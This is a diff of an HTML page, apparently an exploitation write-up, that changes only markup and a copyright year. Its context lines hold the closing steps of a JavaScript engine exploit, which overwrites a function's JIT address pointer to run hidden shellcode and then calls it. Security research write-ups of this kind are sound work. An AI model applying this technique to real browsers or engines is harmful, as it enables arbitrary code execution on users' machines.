 </span></span><span class="line"><span class="cl">    <span class="nx">print</span><span class="p">(</span><span class="nx">i</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">sc_start</span> <span class="o">=</span> <span class="nx">doubleAddBigInt</span><span class="p">(</span><span class="nx">code_addr</span><span class="p">,</span> <span class="nx">i</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl">    <span class="nx">check</span> <span class="o">=</span> <span class="nx">read</span><span class="p">(</span><span class="nx">sc_start</span><span class="p">)</span>
@@ -1716,13 +1716,13 @@
 </span></span><span class="line"><span class="cl"><span class="p">}</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// Our real payload start 8 bytes after it
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">sc_start</span> <span class="o">=</span> <span class="nx">doubleAddBigInt</span><span class="p">(</span><span class="nx">sc_start</span><span class="p">,</span> <span class="mh">0x8</span><span class="nx">n</span><span class="p">)</span>
+</span></span></span><span class="line"><span class="cl"><span class="nx">sc_start</span> <span class="o">=</span> <span class="nx">doubleAddBigInt</span><span class="p">(</span><span class="nx">sc_start</span><span class="p">,</span> <span class="mh">0x8</span><span class="nx">n</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// Overwrite the jit address pointer of our sc func to point to our hidden shellcode
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">write</span><span class="p">(</span><span class="nx">jit_addr</span><span class="p">,</span> <span class="nx">sc_start</span><span class="p">)</span>
+</span></span></span><span class="line"><span class="cl"><span class="nx">write</span><span class="p">(</span><span class="nx">jit_addr</span><span class="p">,</span> <span class="nx">sc_start</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// Call our shell
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">sc</span><span class="p">()</span>
+</span></span></span><span class="line"><span class="cl"><span class="nx">sc</span><span class="p">()</span>
 </span></span></code></pre></td></tr></table>
 </div>
 </div><h1 id="social-media">Social Media</h1>
@@ -1767,7 +1767,7 @@
 </div>
 </article></div>
             </main><footer class="footer">
-        <div class="footer-container"><div class="footer-line" itemscope itemtype="http://schema.org/CreativeWork"><i class="far fa-copyright fa-fw" aria-hidden="true"></i><span itemprop="copyrightYear">2019 - 2025</span><span class="author" itemprop="copyrightHolder">&nbsp;<a href="/" target="_blank"></a></span></div>
+        <div class="footer-container"><div class="footer-line" itemscope itemtype="http://schema.org/CreativeWork"><i class="far fa-copyright fa-fw" aria-hidden="true"></i><span itemprop="copyrightYear">2019 - 2026</span><span class="author" itemprop="copyrightHolder">&nbsp;<a href="/" target="_blank"></a></span></div>
         </div>
     </footer></div>
 
